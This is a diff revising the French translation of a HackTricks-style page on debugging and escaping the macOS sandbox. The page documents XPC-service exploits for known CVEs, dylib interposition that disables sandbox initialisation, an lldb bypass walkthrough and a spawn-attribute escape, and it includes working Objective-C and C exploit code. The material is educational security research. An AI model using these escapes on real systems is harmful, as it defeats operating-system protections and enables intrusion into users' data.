@@ -1,57 +1,57 @@
-# macOS Sandbox Debug & Bypass
+# <span class="translation-source-anchor" id="macos-sandbox-debug--bypass"></span>Débogage et contournement du bac à sable de macOS
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Processus de chargement du sandbox
+## <span class="translation-source-anchor" id="sandbox-loading-process"></span>Processus de chargement du bac à sable
 
-<figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Image tirée de <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
+<figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Image de <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
 
-Dans l’image précédente, on peut observer **comment le sandbox est chargé** lorsqu’une application dotée de l’entitlement **`com.apple.security.app-sandbox`** est exécutée.
+Dans l’image précédente, on peut observer **comment le bac à sable est chargé** lorsqu’une application dotée du droit **`com.apple.security.app-sandbox`** est exécutée.
 
-Le compilateur lie `/usr/lib/libSystem.B.dylib` au binaire.
+Le compilateur lie `/usr/lib/libSystem.B.dylib` au fichier binaire.
 
-Ensuite, **`libSystem.B`** appelle plusieurs fonctions jusqu’à ce que **`xpc_pipe_routine`** envoie les entitlements de l’application à **`securityd`**. Securityd vérifie si le processus doit être placé en quarantaine dans le sandbox et, si c’est le cas, l’y place.\
-Enfin, le sandbox est activé par un appel à **`__sandbox_ms`**, qui appelle **`__mac_syscall`**.<sup>[[1]](#references)[[3]](#references)</sup>
+Ensuite, **`libSystem.B`** appelle plusieurs fonctions jusqu’à ce que **`xpc_pipe_routine`** envoie les droits de l’application à **`securityd`**. Securityd vérifie si le processus doit être mis en quarantaine dans le bac à sable et, le cas échéant, le met en quarantaine.\
+Enfin, le bac à sable est activé par un appel à **`__sandbox_ms`**, qui appelle **`__mac_syscall`**.<sup>[[1]](#references)[[3]](#references)</sup>
 
-## Contournements possibles
+## <span class="translation-source-anchor" id="possible-bypasses"></span>Contournements possibles
 
-### Contournement de l’attribut de quarantaine
+### <span class="translation-source-anchor" id="bypassing-quarantine-attribute"></span>Contourner l’attribut de quarantaine
 
-**Les fichiers créés par des processus sandboxés** se voient ajouter l’**attribut de quarantaine** afin d’empêcher les sandbox escapes : si vous déposez une nouvelle application et tentez de la lancer, le flag de quarantaine l’en empêche. Par conséquent, **si vous pouvez déposer un fichier ou un dossier *sans* l’attribut de quarantaine, vous pouvez échapper à l’App Sandbox** — il suffit de déposer un bundle `.app` et de le lancer avec `open`, puisque le processus nouvellement lancé s’exécute sous LaunchServices, et non dans votre sandbox.
+**Les fichiers créés par des processus exécutés dans un bac à sable** reçoivent l’**attribut de quarantaine** afin d’empêcher les évasions du bac à sable : si vous déposez une nouvelle application et tentez de la lancer, le marqueur de quarantaine l’en empêche. Par conséquent, **si vous pouvez déposer un fichier ou un dossier *sans* l’attribut de quarantaine, vous pouvez sortir du bac à sable des applications** — il suffit de déposer un paquet `.app` et de le lancer avec `open`, puisque le processus nouvellement lancé s’exécute sous LaunchServices et non dans votre bac à sable.
 
-La méthode fiable pour effectuer un **dépôt sans quarantaine** consiste à demander à **un autre processus de créer le fichier à votre place**. Comme l’explique [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) de Mickey Jin, l’**App Sandbox** marque les fichiers déposés comme étant en quarantaine, contrairement aux **services XPC exécutés sous le Service Sandbox**. Plusieurs services XPC non authentifiés pouvaient donc servir de primitive de « blanchiment de quarantaine » :<sup>[[4]](#references)</sup>
+Pour obtenir de manière fiable un **dépôt sans quarantaine** , il faut demander à **un autre processus de créer le fichier à votre place**. Comme le décrit Mickey Jin dans [**Une nouvelle ère d’évasions du bac à sable de macOS**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/), le **bac à sable des applications** marque les fichiers déposés comme étant en quarantaine, mais **ce n’est pas le cas des services XPC exécutés dans le bac à sable des services**. Plusieurs services XPC sans authentification pouvaient donc servir de primitive de « blanchiment de quarantaine » :<sup>[[4]](#references)</sup>
 
-- **CVE-2023-27944** (`TrialArchivingService`) et **CVE-2023-32414** (`ArchiveService`) : extraire une archive transmise par une application sandboxée vers un emplacement choisi **sans propager le xattr de quarantaine au contenu extrait**.
-- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`) : une traversée de chemin dans `submitSignpostDataWithConfig:` permettait de créer **des répertoires arbitraires sans quarantaine**, ce qui suffit à créer toute la structure d’un bundle `.app` en dehors du conteneur.
-- **CVE-2024-27864** (`diskimagescontroller.xpc`) : monter une image DMG en quarantaine **sans mettre en quarantaine le périphérique résultant**, ce qui permet de lancer les applications présentes sur le volume monté.
+- **CVE-2023-27944** (`TrialArchivingService`) et **CVE-2023-32414** (`ArchiveService`) : extraire une archive fournie par une application exécutée dans un bac à sable vers un emplacement choisi, **sans propager l’attribut étendu de quarantaine** au contenu extrait.
+- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`) : une traversée de chemin dans `submitSignpostDataWithConfig:` permettait de créer **des répertoires arbitraires sans quarantaine**, ce qui suffit à construire toute la structure d’un paquet `.app` hors du conteneur.
+- **CVE-2024-27864** (`diskimagescontroller.xpc`) : monte une image disque DMG mise en quarantaine **sans mettre en quarantaine le périphérique obtenu**, ce qui permet de lancer les applications présentes sur le volume monté.
 
 > [!TIP]
-> L’extraction **supprime généralement le bit d’autorisation d’exécution**. La solution de contournement utilisée dans CVE-2023-27944 consistait à placer un **lien symbolique** vers un binaire système signé existant (par exemple, `/System/Library/CoreServices/Automator Application Stub`) comme exécutable principal du bundle, ce qui permet de le lancer sans avoir besoin de `+x` sur un fichier déposé.
+> L’extraction **supprime généralement le bit d’autorisation d’exécution**. Le contournement utilisé pour CVE-2023-27944 consistait à placer un **lien symbolique** vers un binaire système signé existant (par ex. `/System/Library/CoreServices/Automator Application Stub`) comme exécutable principal du paquet, ce qui permet de le lancer sans avoir besoin de définir `+x` sur un fichier déposé.
 
 > [!CAUTION]
-> Cela fonctionne parce que la vérification se base sur le **flag de l’élément lancé** : *« Lorsqu’une application ou un autre code exécutable est lancé depuis le Finder ou l’interface graphique, macOS vérifie son flag de quarantaine avant de le charger »*, puis seulement *« il est transmis à Gatekeeper pour les vérifications de sécurité complètes de la “première exécution” »* ([Explication : Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). L’absence de flag sur le bundle que vous lancez signifie qu’il n’y a pas de vérification par Gatekeeper — c’est précisément la primitive fournie par les CVE ci-dessus.<sup>[[5]](#references)</sup>
+> La raison pour laquelle cela fonctionne est que la vérification repose sur le **marqueur de l’élément lancé** : *« Lorsqu’une application ou un autre code exécutable est lancé depuis le Finder ou l’interface graphique, macOS vérifie son marqueur de quarantaine avant de le charger »*, et ce n’est qu’ensuite qu’*« il est transmis à Gatekeeper pour les vérifications de sécurité complètes lors de la première exécution »* ([Explication : la quarantaine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Si le paquet que vous lancez n’a pas de marqueur, Gatekeeper n’intervient pas — c’est précisément la primitive fournie par les CVE ci-dessus.<sup>[[5]](#references)</sup>
 >
-> Notez que si un bundle `.app` a déjà été autorisé à s’exécuter (il possède un xattr de quarantaine avec le flag « autorisé à s’exécuter »), vous pourriez aussi l’exploiter... sauf que vous ne pouvez désormais pas écrire dans les bundles **`.app`**, à moins de disposer de permissions TCC privilégiées (ce qui ne sera pas votre cas dans un sandbox).
+> Notez que si un paquet `.app` a déjà été autorisé à s’exécuter (il possède un attribut étendu de quarantaine dont le marqueur indique « autorisé à s’exécuter »), vous pourriez aussi l’exploiter… sauf que vous ne pouvez désormais plus écrire dans les paquets **`.app`** , à moins de disposer de certaines autorisations TCC privilégiées (ce qui ne sera pas le cas dans un bac à sable).
 
-### Exploitation de la fonctionnalité Open
+### <span class="translation-source-anchor" id="abusing-open-functionality"></span>Abus de la fonctionnalité Open
 
-Les [**derniers exemples de contournement du sandbox de Word**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv) montrent comment la fonctionnalité CLI **`open`** peut être exploitée pour contourner le sandbox.
+Dans les [**derniers exemples de contournement du bac à sable de Word**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv), on peut voir comment la fonctionnalité CLI **`open`** pourrait être détournée pour contourner le bac à sable.
 
 
 {{#ref}}
 macos-office-sandbox-bypasses.md
 {{#endref}}
 
-### Launch Agents/Daemons
+### <span class="translation-source-anchor" id="launch-agentsdaemons"></span>Agents/démons de lancement
 
-Même si une application est **censée être sandboxée** (`com.apple.security.app-sandbox`), il est possible de contourner le sandbox si elle est **exécutée depuis un LaunchAgent** (`~/Library/LaunchAgents`), par exemple.\
-Comme l’explique [**cet article**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818), si vous voulez obtenir de la persistance avec une application sandboxée, vous pouvez la faire exécuter automatiquement comme LaunchAgent et éventuellement injecter du code malveillant via les variables d’environnement DyLib.<sup>[[6]](#references)</sup>
+Même si une application est **censée être confinée dans un bac à sable** (`com.apple.security.app-sandbox`), il est possible de contourner le bac à sable si elle est **lancée depuis un LaunchAgent** (`~/Library/LaunchAgents`), par exemple.\
+Comme expliqué dans [**cet article**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818), si vous souhaitez assurer la persistance d’une application confinée dans un bac à sable, vous pouvez la faire exécuter automatiquement en tant que LaunchAgent et éventuellement injecter du code malveillant via des variables d’environnement DyLib.<sup>[[6]](#references)</sup>
 
-### Exploitation des emplacements de démarrage automatique
+### <span class="translation-source-anchor" id="abusing-auto-start-locations"></span>Détournement des emplacements de démarrage automatique
 
-Si un processus sandboxé peut **écrire** à un emplacement où **une application non sandboxée exécutera ensuite le binaire**, il pourra **s’échapper en y plaçant simplement** le binaire. `~/Library/LaunchAgents` et `/System/Library/LaunchDaemons` sont de bons exemples de ce type d’emplacements.
+Si un processus confiné dans un bac à sable peut **écrire** à un emplacement où **une application non confinée exécutera ultérieurement le binaire**, il pourra **s’échapper en y déposant simplement** le binaire. `~/Library/LaunchAgents` et `/System/Library/LaunchDaemons` sont de bons exemples de ce type d’emplacement.
 
-Pour cela, vous pourriez même avoir besoin de **2 étapes** : faire exécuter votre code par un processus doté d’un **sandbox plus permissif** (`file-read*`, `file-write*`), afin que ce code écrive à un emplacement où il sera **exécuté sans sandbox**.
+Pour cela, deux étapes **peuvent** même être nécessaires : faire en sorte qu’un processus doté d’un **bac à sable moins restrictif** (`file-read*`, `file-write*`) exécute votre code, qui écrira alors à un emplacement où il sera **exécuté sans confinement**.
 
 Consultez cette page sur les **emplacements de démarrage automatique** :
 
@@ -60,22 +60,22 @@ Consultez cette page sur les **emplacements de démarrage automatique** :
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-### Exploitation d’autres processus
+### <span class="translation-source-anchor" id="abusing-other-processes"></span>Détournement d’autres processus
 
-Si, à partir du processus sandboxé, vous parvenez à **compromettre d’autres processus** exécutés dans des sandbox moins restrictifs (ou sans sandbox), vous pourrez échapper à leur sandbox :
+Si, à partir du processus confiné dans le bac à sable, vous parvenez à **compromettre d’autres processus** exécutés dans des bacs à sable moins restrictifs (ou sans bac à sable), vous pourrez vous échapper vers leurs bacs à sable :
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-### Services Mach système et utilisateur disponibles
+### <span class="translation-source-anchor" id="available-system-and-user-mach-services"></span>Services Mach système et utilisateur disponibles
 
-Le sandbox permet également de communiquer avec certains **services Mach** via XPC, définis dans le profil `application.sb`. Si vous parvenez à **exploiter** l’un de ces services, vous pourrez peut-être **échapper au sandbox**.
+Le bac à sable permet également de communiquer avec certains **services Mach** via XPC, définis dans le profil `application.sb`. Si vous parvenez à **détourner** l’un de ces services, vous pourriez **vous échapper du bac à sable**.
 
-Comme indiqué dans [cet writeup](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/), les informations sur les services Mach sont stockées dans `/System/Library/xpc/launchd.plist`. Il est possible de trouver tous les services Mach système et utilisateur en recherchant `<string>System</string>` et `<string>User</string>` dans ce fichier.<sup>[[4]](#references)</sup>
+Comme indiqué dans [cet article technique](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/), les informations sur les services Mach sont stockées dans `/System/Library/xpc/launchd.plist`. Il est possible de trouver tous les services Mach système et utilisateur en recherchant `<string>System</string>` et `<string>User</string>` dans ce fichier.<sup>[[4]](#references)</sup>
 
-De plus, il est possible de vérifier si un service Mach est accessible à une application sandboxée en appelant `bootstrap_look_up` :
+De plus, il est possible de vérifier si un service Mach est accessible à une application confinée dans un bac à sable en appelant `bootstrap_look_up` :
 
 ```objectivec
 void checkService(const char *serviceName) {
@@ -100,32 +100,32 @@ void print_available_xpc(void) {
 }
 ```
 
-### Services Mach PID disponibles
+### <span class="translation-source-anchor" id="available-pid-mach-services"></span>Services Mach PID disponibles
 
-Ces services Mach ont été exploités pour la première fois afin de [s'échapper du sandbox dans cet article](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). À cette époque, **tous les services XPC requis** par une application et son framework étaient visibles dans le domaine PID de l'application (il s'agit de services Mach dont le `ServiceType` est `Application`).<sup>[[4]](#references)</sup>
+Ces services Mach ont d’abord été détournés pour [s’échapper du bac à sable dans cet article technique](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). À cette époque, **tous les services XPC requis** par une application et son framework étaient visibles dans le domaine PID de l’application (il s’agit de services Mach dont `ServiceType` a pour valeur `Application`).<sup>[[4]](#references)</sup>
 
-Pour **contacter un service XPC du domaine PID**, il suffit de l'enregistrer dans l'application avec une ligne telle que :
+Pour **contacter un service XPC du domaine PID**, il suffit de l’enregistrer dans l’application avec une ligne telle que :
 
 ```objectivec
 [[NSBundle bundleWithPath:@“/System/Library/PrivateFrameworks/ShoveService.framework"]load];
 ```
 
-De plus, il est possible de trouver tous les services Mach **Application** en recherchant `<string>Application</string>` dans `System/Library/xpc/launchd.plist`.
+De plus, il est possible de trouver tous les services Mach de type **Application** en recherchant `<string>Application</string>` dans `System/Library/xpc/launchd.plist`.
 
-Une autre façon de trouver des services xpc valides consiste à vérifier ceux qui se trouvent dans :
+Une autre façon de trouver des services XPC valides consiste à vérifier ceux qui se trouvent dans :
 
 ```bash
 find /System/Library/Frameworks -name "*.xpc"
 find /System/Library/PrivateFrameworks -name "*.xpc"
 ```
 
-Plusieurs exemples d’exploitation de cette technique sont présentés dans le [**writeup original**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Voici toutefois quelques exemples résumés.<sup>[[4]](#references)</sup>
+Plusieurs exemples de détournement de cette technique figurent dans [**l’article technique original**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) ; voici toutefois quelques exemples résumés.<sup>[[4]](#references)</sup>
 
 #### /System/Library/PrivateFrameworks/StorageKit.framework/XPCServices/storagekitfsrunner.xpc
 
-Ce service accepte toutes les connexions XPC en renvoyant toujours `YES`, et la méthode `runTask:arguments:withReply:` exécute une commande arbitraire avec des paramètres arbitraires.
+Ce service permet toutes les connexions XPC en renvoyant toujours `YES`, et la méthode `runTask:arguments:withReply:` exécute une commande arbitraire avec des paramètres arbitraires.
 
-L’exploit était « aussi simple que ceci » :
+L’exploitation était « aussi simple que » :
 
 ```objectivec
 @protocol SKRemoteTaskRunnerProtocol
@@ -150,9 +150,9 @@ void exploit_storagekitfsrunner(void) {
 
 Ce service XPC autorisait tous les clients en renvoyant toujours `YES`, et la méthode `createZipAtPath:hourThreshold:withReply:` acceptait le chemin d’un dossier et le compressait dans un fichier ZIP.
 
-Il est donc possible de générer une fausse structure de dossier d’application, de la compresser, puis de la décompresser et de l’exécuter pour échapper au sandbox, car les nouveaux fichiers n’auront pas l’attribut de quarantaine.
+Il est donc possible de créer une fausse arborescence de dossiers d’application, de la compresser, puis de la décompresser et de l’exécuter pour sortir du bac à sable, car les nouveaux fichiers ne posséderont pas l’attribut de quarantaine.
 
-L’exploit était le suivant :
+L’exploitation était :
 
 ```objectivec
 @protocol AudioAnalyticsHelperServiceProtocol
@@ -193,9 +193,9 @@ void exploit_AudioAnalyticsHelperService(void) {
 
 #### /System/Library/PrivateFrameworks/WorkflowKit.framework/XPCServices/ShortcutsFileAccessHelper.xpc
 
-Ce service XPC permet d'accorder un accès en lecture et en écriture à une URL arbitraire au client XPC via la méthode `extendAccessToURL:completion:`, qui acceptait n'importe quelle connexion. Comme le service XPC dispose de FDA, il est possible d'abuser de ces permissions pour contourner complètement TCC.
+Ce service XPC permet d’accorder un accès en lecture et en écriture à une URL arbitraire au client XPC via la méthode `extendAccessToURL:completion:`, qui acceptait n’importe quelle connexion. Comme le service XPC dispose d’un accès complet au disque (FDA), il est possible d’abuser de ces autorisations pour contourner complètement TCC.
 
-L'exploit était le suivant :
+L’exploitation était :
 
 ```objectivec
 @protocol WFFileAccessHelperProtocol
@@ -225,25 +225,25 @@ void expoit_ShortcutsFileAccessHelper(NSString *target) {
 }
 ```
 
-### Compilation statique et liaison dynamique
+### <span class="translation-source-anchor" id="static-compiling--dynamically-linking"></span>Compilation statique et liaison dynamique
 
-[**Cette recherche**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) a découvert 2 façons de contourner le Sandbox. Comme le sandbox est appliqué depuis le userland au chargement de la bibliothèque **libSystem**, un binaire qui pourrait éviter de la charger ne serait jamais soumis au sandbox :<sup>[[2]](#references)</sup>
+[**Cette recherche**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) a découvert deux façons de contourner le bac à sable. Comme celui-ci est appliqué depuis l’espace utilisateur au chargement de la bibliothèque **libSystem** , un binaire qui pourrait éviter de la charger ne serait jamais soumis au bac à sable :<sup>[[2]](#references)</sup>
 
 - Si le binaire était **entièrement compilé statiquement**, il pourrait éviter de charger cette bibliothèque.
-- Si le **binaire n’avait pas besoin de charger de bibliothèques** (car le linker se trouve également dans libSystem), il n’aurait pas besoin de charger libSystem.
+- Si le **binaire n’avait pas besoin de charger de bibliothèques** (car l’éditeur de liens se trouve lui aussi dans libSystem), il n’aurait pas besoin de charger libSystem.
 
-### Shellcodes
+### <span class="translation-source-anchor" id="shellcodes"></span>Codes shell
 
-Notez que **même les shellcodes** en ARM64 doivent être liés à `libSystem.dylib` :
+Notez que **même le code shell** en ARM64 doit être lié à `libSystem.dylib` :
 
 ```bash
 ld -o shell shell.o -macosx_version_min 13.0
 ld: dynamic executables or dylibs must link with libSystem.dylib for architecture arm64
 ```
 
-### Restrictions non héritées
+### <span class="translation-source-anchor" id="not-inherited-restrictions"></span>Restrictions non héritées
 
-Comme expliqué dans le **[bonus de ce writeup](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)**, une restriction de sandbox comme :<sup>[[4]](#references)</sup>
+Comme expliqué dans le **[bonus de cet article](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** , une restriction du bac à sable telle que :<sup>[[4]](#references)</sup>
 
 ```
 (version 1)
@@ -251,7 +251,7 @@ Comme expliqué dans le **[bonus de ce writeup](https://jhftss.github.io/A-New-E
 (deny file-write* (literal "/private/tmp/sbx"))
 ```
 
-peut être contourné par un nouveau processus qui exécute, par exemple :
+peut être contournée en lançant un nouveau processus, par exemple :
 
 ```bash
 mkdir -p /tmp/poc.app/Contents/MacOS
@@ -260,13 +260,13 @@ chmod +x /tmp/poc.app/Contents/MacOS/poc
 open /tmp/poc.app
 ```
 
-Cependant, bien sûr, ce nouveau processus n’héritera pas des entitlements ni des privilèges du processus parent.
+Cependant, bien sûr, ce nouveau processus n’héritera pas des droits ni des privilèges du processus parent.
 
-### Remplacer un sandbox hérité avec des attributs de spawn (anciennes versions de macOS)
+### <span class="translation-source-anchor" id="replacing-an-inherited-sandbox-with-spawn-attributes-older-macos"></span>Remplacer un bac à sable hérité à l’aide d’attributs de lancement (anciennes versions de macOS)
 
-Un processus enfant lancé avec `posix_spawn()` hérite normalement du sandbox de son parent. Sur les versions de macOS antérieures au correctif de février 2026, un parent sandboxé pouvait plutôt transmettre un **nom de profil intégré** à la MAC policy `Sandbox` via `posix_spawnattr_setmacpolicyinfo_np()`. Le processus enfant recevait alors ce profil *à la place* des restrictions du parent. Le profil intégré `no-network` autorisait toujours l’accès au répertoire personnel de l’utilisateur : un processus enfant tel que `/bin/bash` pouvait donc agir sur des fichiers auxquels le parent App Sandbox n’avait pas accès. Cela diffère de la [méthode LaunchServices `open`](#not-inherited-restrictions), où un service distinct lance le processus. Voir [les attributs de spawn propres aux politiques MACF](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) pour connaître le chemin général des entrées.<sup>[[7]](#references)</sup>
+Un processus enfant créé par un `posix_spawn()` normal hérite du bac à sable de son parent. Dans les versions de macOS antérieures au correctif de février 2026, un processus parent soumis au bac à sable pouvait plutôt transmettre un **nom de profil intégré** à la politique MAC `Sandbox` au moyen de `posix_spawnattr_setmacpolicyinfo_np()`. L’enfant recevait alors ce profil *à la place* des restrictions de son parent. Le profil intégré `no-network` autorisait toujours l’accès au dossier personnel de l’utilisateur ; un enfant tel que `/bin/bash` pouvait donc agir sur des fichiers auxquels le parent soumis à App Sandbox n’avait pas accès. Cela diffère de la [méthode `open` de LaunchServices](#not-inherited-restrictions), où un service distinct lance le processus. Consultez [Attributs de lancement propres à la politique MAC](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) pour connaître le cheminement général des données d’entrée.<sup>[[7]](#references)</sup>
 
-Pour tester cette limite sur un **hôte macOS concerné et isolé**, créez un canary inoffensif dans le répertoire personnel, en dehors du conteneur de l’application. Depuis un parent déjà sandboxé, lancez d’abord le même processus enfant avec `posix_spawn()` normal, puis avec un blob d’attributs de spawn Sandbox sélectionnant `no-network` ; comparez si le processus enfant peut lire le canary. L’extrait suivant utilise la définition privée de `sandbox_spawnattr_t` et les déclarations de fonctions du [lanceur d’exemple](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec) de Siguza. Ajoutez une gestion normale des erreurs lorsque vous l’intégrez à une application de test.<sup>[[7]](#references)[[8]](#references)</sup>
+Pour tester la limite sur un **hôte macOS affecté et isolé**, créez un fichier témoin inoffensif dans le répertoire personnel, hors du conteneur de l’application. Lancez d’abord le même processus enfant depuis un parent déjà placé en bac à sable avec `posix_spawn()` ordinaire, puis avec un blob d’attributs de lancement Sandbox sélectionnant `no-network` ; comparez si le processus enfant peut lire le fichier témoin. Le fragment suivant utilise la définition privée de `sandbox_spawnattr_t` et les déclarations de fonctions du [programme de lancement d’exemple](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec) de Siguza. Ajoutez une gestion normale des erreurs lorsque vous l’intégrez à une application de test.<sup>[[7]](#references)[[8]](#references)</sup>
 
 ```c
 sandbox_spawnattr_t sb;
@@ -281,11 +281,11 @@ int err = posix_spawn(&pid, "/bin/bash", NULL, &attr, argv, environ);
 if (!err) waitpid(pid, NULL, 0);
 ```
 
-Un retour réussi de `posix_spawn()` ne prouve pas qu’il y a eu échappement : vérifiez les **accès effectifs du processus enfant aux fichiers** par rapport à la référence habituelle d’un enfant. Sur les systèmes corrigés, les profils intégrés demandés par un appelant déjà sandboxé sont rejetés, sauf si celui-ci possède l’entitlement privé `com.apple.private.security.sandbox-spawnattrs`. Ne considérez pas ce comportement historique comme un bypass actuel.<sup>[[7]](#references)</sup>
+Un retour réussi de `posix_spawn()` ne prouve pas qu’il y a eu évasion : vérifiez les **droits d’accès effectifs du processus enfant aux fichiers** par rapport à la référence du processus enfant ordinaire. Les systèmes corrigés rejettent un profil intégré demandé par un appelant déjà placé en bac à sable, sauf si celui-ci possède l’autorisation privée `com.apple.private.security.sandbox-spawnattrs`. Ne considérez pas ce comportement historique comme un contournement actuel.<sup>[[7]](#references)</sup>
 
-### Entitlements
+### <span class="translation-source-anchor" id="entitlements"></span>Autorisations
 
-Notez que certaines **actions** peuvent être **autorisées par le sandbox** si une application possède un **entitlement** spécifique, par exemple :
+Notez que même si certaines **actions** peuvent être **autorisées par le bac à sable** si une application possède une **autorisation** spécifique, comme dans :
 
 ```scheme
 (when (entitlement "com.apple.security.network.client")
@@ -297,15 +297,16 @@ Notez que certaines **actions** peuvent être **autorisées par le sandbox** si 
              [...]
 ```
 
-### Interposting Bypass
+### <span class="translation-source-anchor" id="interposting-bypass"></span>Contournement par interposition
 
-Pour plus d’informations sur **Interposting**, consultez :
+Pour plus d’informations sur l’**interposition** , consultez :
+
 
 {{#ref}}
 ../../../macos-proces-abuse/macos-function-hooking.md
 {{#endref}}
 
-#### Interpost `_libsecinit_initializer` pour empêcher le sandboxing
+#### <span class="translation-source-anchor" id="interpost-_libsecinit_initializer-to-prevent-the-sandbox"></span>Interposer `_libsecinit_initializer` pour empêcher le bac à sable
 
 ```c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -331,7 +332,7 @@ _libsecinit_initializer called
 Sandbox Bypassed!
 ```
 
-#### Interpost `__mac_syscall` pour empêcher le Sandbox
+#### <span class="translation-source-anchor" id="interpost-__mac_syscall-to-prevent-the-sandbox"></span>Interposer `__mac_syscall` pour empêcher le bac à sable
 
 ```c:interpose.c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -377,9 +378,9 @@ __mac_syscall invoked. Policy: Sandbox, Call: 4
 Sandbox Bypassed!
 ```
 
-### Déboguer & bypass Sandbox avec lldb
+### <span class="translation-source-anchor" id="debug--bypass-sandbox-with-lldb"></span>Déboguer et contourner le bac à sable avec lldb
 
-Compilons une application qui devrait être sandboxée :
+Compilons une application qui devrait être placée en bac à sable :
 
 {{#tabs}}
 {{#tab name="sand.c"}}
@@ -435,14 +436,14 @@ codesign -s <cert-name> --entitlements entitlements.xml sand
 ```
 
 > [!CAUTION]
-> L’application essaiera de **lire** le fichier **`~/Desktop/del.txt`**, ce que le **Sandbox ne permettra pas**.\
-> Créez-y un fichier, car une fois le Sandbox contourné, l’application pourra le lire :
+> L’application tentera de **lire** le fichier **`~/Desktop/del.txt`**, ce que le **bac à sable ne permettra pas**.\
+> Créez-y un fichier, car une fois le bac à sable contourné, l’application pourra le lire :
 >
 > ```bash
 > echo "Sandbox Bypassed" > ~/Desktop/del.txt
 > ```
 
-Déboguons l’application pour voir quand le Sandbox est chargé :
+Déboguons l’application pour voir à quel moment le bac à sable est chargé :
 
 ```bash
 # Load app in debugging
@@ -521,17 +522,17 @@ Sandbox Bypassed!
 Process 2517 exited with status = 0 (0x00000000)
 ```
 
-> [!WARNING] > **Même après le contournement du Sandbox, TCC demandera à l’utilisateur s’il souhaite autoriser le processus à lire les fichiers du Bureau**
+> [!WARNING] > **Même si le bac à sable est contourné, TCC** demandera à l’utilisateur s’il souhaite autoriser le processus à lire les fichiers du bureau
 
 ## <span class="translation-source-anchor" id="references"></span>Références
 
-- [1] [Jonathan Levin - Le Sandbox d’Apple : plus profondément dans le bourbier (diapositives HITB GSEC 2016)](http://newosxbook.com/files/HITSB.pdf)
-- [2] [Saagar Jha - Évasion du Sandbox du Mac App Store](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
-- [3] [Jonathan Levin - Le Sandbox d’Apple : plus profondément dans le bourbier (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
-- [4] [Mickey Jin - Une nouvelle ère des Sandbox Escapes de macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (unquarantined drops via XPC services: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
-- [5] [The Eclectic Light Company - Explication : Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox) : macOS TCC Bypass avec Telegram via DyLib Injection (Partie 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Échapper au Sandbox d’Apple en lançant un exécutable](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [1] [Jonathan Levin - Le bac à sable d’Apple : au cœur du bourbier (diapositives HITB GSEC 2016)](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha - Évasion du bac à sable du Mac App Store](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin - Le bac à sable d’Apple : au cœur du bourbier (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin - Une nouvelle ère d’évasions du bac à sable de macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (dépôts non mis en quarantaine via des services XPC : CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
+- [5] [The Eclectic Light Company - Explication : la quarantaine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety - CVE-2023-26818 (bac à sable) : contournement de macOS TCC avec Telegram par injection de DyLib (partie 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [Échapper au bac à sable d’Apple en lançant un exécutable](https://wts.dev/posts/sandbox-spawnattrs-escape/)
 - [8] [Siguza - sandbox-exec, mais pour les profils intégrés](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
